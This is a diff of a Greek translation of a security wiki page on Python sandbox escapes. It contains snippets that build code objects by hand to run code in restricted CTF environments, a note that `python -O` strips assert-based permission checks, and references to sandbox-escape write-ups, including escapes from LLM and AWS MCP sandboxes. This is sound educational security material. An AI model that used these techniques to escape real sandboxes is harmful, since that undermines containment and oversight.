+> Στο ακόλουθο παράδειγμα, θα πάρουμε απευθείας από το αντικείμενο κώδικα της συνάρτησης όλα τα δεδομένα που χρειάζονται για την αναδημιουργία της. Σε ένα **πραγματικό παράδειγμα**, όλες οι **τιμές** για την εκτέλεση της συνάρτησης **`code_type`** είναι αυτές που **θα χρειαστεί να διαρρεύσουν**.
 
 ```python
 fc = get_flag.__code__
@@ -1171,12 +1171,12 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 #ThisIsTheFlag
 ```
 
-### Παράκαμψη Άμυνας
+### <span class="translation-source-anchor" id="bypass-defenses"></span>Παράκαμψη αμυντικών μηχανισμών
 
-Στα προηγούμενα παραδείγματα, στην αρχή αυτής της ανάρτησης, μπορείτε να δείτε **πώς να εκτελέσετε οποιονδήποτε κώδικα python χρησιμοποιώντας τη συνάρτηση `compile`**. Αυτό είναι ενδιαφέρον, επειδή μπορείτε να **εκτελέσετε ολόκληρα scripts** με loops και τα πάντα σε **μία γραμμή** (και θα μπορούσαμε να κάνουμε το ίδιο χρησιμοποιώντας το **`exec`**).\
-Σε κάθε περίπτωση, μερικές φορές μπορεί να είναι χρήσιμο να **δημιουργήσετε** ένα **compiled object** σε ένα τοπικό μηχάνημα και να το εκτελέσετε στο **CTF μηχάνημα** (για παράδειγμα, επειδή δεν έχουμε τη συνάρτηση `compiled` στο CTF).
+Στα προηγούμενα παραδείγματα, στην αρχή αυτής της ανάρτησης, μπορείτε να δείτε **πώς να εκτελέσετε οποιονδήποτε κώδικα Python χρησιμοποιώντας τη συνάρτηση `compile`**. Αυτό είναι ενδιαφέρον, επειδή μπορείτε να **εκτελέσετε ολόκληρα σκριπτ** , με βρόχους και όλα τα σχετικά, σε **μία γραμμή** (και θα μπορούσαμε να κάνουμε το ίδιο χρησιμοποιώντας την **`exec`**).\
+Τέλος πάντων, μερικές φορές μπορεί να φανεί χρήσιμο να **δημιουργήσετε** ένα **μεταγλωττισμένο αντικείμενο** σε ένα τοπικό μηχάνημα και να το εκτελέσετε στο **μηχάνημα του CTF** (για παράδειγμα, επειδή δεν διαθέτουμε τη συνάρτηση `compiled` στο CTF).
 
-Για παράδειγμα, ας κάνουμε compile και ας εκτελέσουμε χειροκίνητα μια συνάρτηση που διαβάζει το _./poc.py_:
+Για παράδειγμα, ας μεταγλωττίσουμε και ας εκτελέσουμε χειροκίνητα μια συνάρτηση που διαβάζει το _./poc.py_:
 
 ```python
 #Locally
@@ -1205,7 +1205,7 @@ codeobj = code_type(0, 0, 3, 64, bytecode, consts, names, (), 'noname', '<module
 function_type(codeobj, mydict, None, None, None)()
 ```
 
-Αν δεν μπορείτε να αποκτήσετε πρόσβαση στα `eval` ή `exec`, μπορείτε να δημιουργήσετε μια **κανονική συνάρτηση**, αλλά η απευθείας κλήση της συνήθως αποτυγχάνει με το μήνυμα: _ο constructor δεν είναι προσβάσιμος σε restricted mode_. Επομένως, χρειάζεστε μια **συνάρτηση εκτός του restricted environment για να καλέσετε αυτήν τη συνάρτηση.**
+Αν δεν μπορείτε να αποκτήσετε πρόσβαση στην `eval` ή στην `exec`, θα μπορούσατε να δημιουργήσετε μια **κατάλληλη συνάρτηση**, αλλά η απευθείας κλήση της συνήθως θα αποτύχει με το μήνυμα: _ο κατασκευαστής δεν είναι προσβάσιμος σε περιορισμένη λειτουργία_. Επομένως, χρειάζεστε μια **συνάρτηση εκτός του περιορισμένου περιβάλλοντος για να καλέσει αυτήν τη συνάρτηση.**
 
 ```python
 #Compile a regular print
@@ -1215,23 +1215,23 @@ f = ftype(ctype(1, 1, 1, 67, '|\x00\x00GHd\x00\x00S', (None,), (), ('s',), 'stdi
 f(42)
 ```
 
-## Αποσυμπίληση μεταγλωττισμένου Python
+## <span class="translation-source-anchor" id="decompiling-compiled-python"></span>Απομεταγλώττιση μεταγλωττισμένης Python
 
-Χρησιμοποιώντας εργαλεία όπως το [**https://www.decompiler.com/**](https://www.decompiler.com), μπορεί κανείς να **αποσυμπιλήσει** δεδομένο μεταγλωττισμένο κώδικα Python.
+Με εργαλεία όπως το [**https://www.decompiler.com/**](https://www.decompiler.com) μπορεί κανείς να **απομεταγλωττίσει** δοσμένο μεταγλωττισμένο κώδικα Python.
 
-**Δείτε αυτό το tutorial**:
+**Δείτε αυτό το εκπαιδευτικό υλικό**:
 
 
 {{#ref}}
 ../../basic-forensic-methodology/specific-software-file-type-tricks/.pyc.md
 {{#endref}}
 
-## Διάφορα για Python
+## <span class="translation-source-anchor" id="misc-python"></span>Διάφορα για την Python
 
-### Assert
+### <span class="translation-source-anchor" id="assert"></span>Ισχυρισμός
 
-Η εκτέλεση της Python με βελτιστοποιήσεις, χρησιμοποιώντας την παράμετρο `-O`, αφαιρεί τις εντολές assert και κάθε κώδικα που εξαρτάται από την τιμή του **debug**.\
-Επομένως, έλεγχοι όπως ο ακόλουθος:<sup>[[6]](#references)</sup>
+Η Python που εκτελείται με βελτιστοποιήσεις μέσω της παραμέτρου `-O` αφαιρεί τις δηλώσεις assert και κάθε κώδικα που εξαρτάται από την τιμή του **debug**.\
+Επομένως, έλεγχοι όπως ο παρακάτω:<sup>[[6]](#references)</sup>
 
 ```python
 def check_permission(super_user):
@@ -1242,27 +1242,27 @@ def check_permission(super_user):
         print(f"\nNot a Super User!!!\n")
 ```
 
-θα παρακαμφθεί
+θα παρακαμφθούν
 
 ## <span class="translation-source-anchor" id="references"></span>Πηγές
 
 - [1] [Pyjail](https://lbarman.ch/blog/pyjail/)
-- [2] [Διαφυγή από Python Sandbox - CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
-- [3] [Διαφυγή από ένα Python sandbox (writeup προκριματικών NdH 2013)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
-- [4] [Διαφυγή από Python 'sandbox'](https://gynvael.coldwind.pl/n/python_sandbox_escape)
-- [5] [Το eval είναι πράγματι επικίνδυνο](https://nedbatchelder.com/blog/201206/eval_really_is_dangerous.html)
-- [6] [Πώς μπορούν να σας χακάρουν τα Assertions](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
-- [7] [CVE-2023-33733 (RCE μέσω αξιολόγησης εκφράσεων στο ReportLab rl_safe_eval) – NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
-- [8] [c53elyas/CVE-2023-33733 PoC και write-up](https://github.com/c53elyas/CVE-2023-33733)
-- [9] [0xdf: University (HTB) – Εκμετάλλευση του xhtml2pdf/ReportLab CVE-2023-33733 για απόκτηση RCE](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
-- [10] [0xdf: HTB Interpreter – RCE στο Mirth Connect μέσω XStream, cracking hash του Mirth και κλιμάκωση προνομίων μέσω αξιολόγησης f-string του Flask](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
-- [11] [SECCON CTF 2022 Quals: writeups των συγγραφέων (English)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
-- [12] [Ανατομία ενός LLM RCE - Ιστολόγιο έρευνας απειλών της CyberArk](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
-- [13] [Writeups συγγραφέων του BuckeyeCTF 2024](https://corgi.rip/posts/buckeye-writeups/)
-- [14] [GeeksforGeeks – Ευπάθεια στη str.format() της Python](https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/)
-- [15] [ur4ndom – GCTF 2022 Treebox](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
+- [2] [Διαφυγή από το περιβάλλον απομόνωσης της Python - CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
+- [3] [Διαφυγή από περιβάλλον απομόνωσης της Python (αναφορά προκριματικών NdH 2013)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
+- [4] [Διαφυγή από το «περιβάλλον απομόνωσης» της Python](https://gynvael.coldwind.pl/n/python_sandbox_escape)
+- [5] [Η eval είναι πράγματι επικίνδυνη](https://nedbatchelder.com/blog/201206/eval_really_is_dangerous.html)
+- [6] [Πώς οι δηλώσεις assert μπορούν να σας κάνουν να πέσετε θύμα χάκερ](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
+- [7] [CVE-2023-33733 (Εκτέλεση απομακρυσμένου κώδικα μέσω αξιολόγησης εκφράσεων στο ReportLab rl_safe_eval) – NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
+- [8] [c53elyas/CVE-2023-33733 PoC και τεχνική ανάλυση](https://github.com/c53elyas/CVE-2023-33733)
+- [9] [0xdf: University (HTB) – Εκμετάλλευση του xhtml2pdf/ReportLab CVE-2023-33733 για απόκτηση δυνατότητας εκτέλεσης απομακρυσμένου κώδικα](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
+- [10] [0xdf: HTB Interpreter – Εκτέλεση απομακρυσμένου κώδικα μέσω Mirth Connect XStream, παραβίαση κατακερματισμένων κωδικών Mirth και κλιμάκωση προνομίων μέσω αξιολόγησης συμβολοσειράς f της Flask](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
+- [11] [SECCON CTF 2022 Quals: λύσεις των συγγραφέων (Αγγλικά)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
+- [12] [Η ανατομία μιας απομακρυσμένης εκτέλεσης κώδικα (RCE) σε LLM - Ιστολόγιο έρευνας απειλών της CyberArk](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
+- [13] [BuckeyeCTF 2024: λύσεις των συγγραφέων](https://corgi.rip/posts/buckeye-writeups/)
+- [14] [GeeksforGeeks – Ευπάθεια στη μέθοδο str.format() της Python](https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/)
+- [15] [ur4ndom – GCTF 2022 Κουτί-δέντρο](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
 - [16] [checkoway.net - Σκέψεις - Pickle](https://checkoway.net/musings/pickle)
-- [17] [Παράκαμψη του Python Sandbox του AWS MCP](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
+- [17] [Παραβιάζοντας το περιβάλλον απομόνωσης Python MCP του AWS](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
 - [18] [PEP 634 - Αντιστοίχιση δομικών μοτίβων: Προδιαγραφή](https://peps.python.org/pep-0634/#class-patterns)
 - [19] [Τεκμηρίωση Python - Ενσωματωμένες συναρτήσεις: `eval()` και `str()`](https://docs.python.org/3/library/functions.html)
 
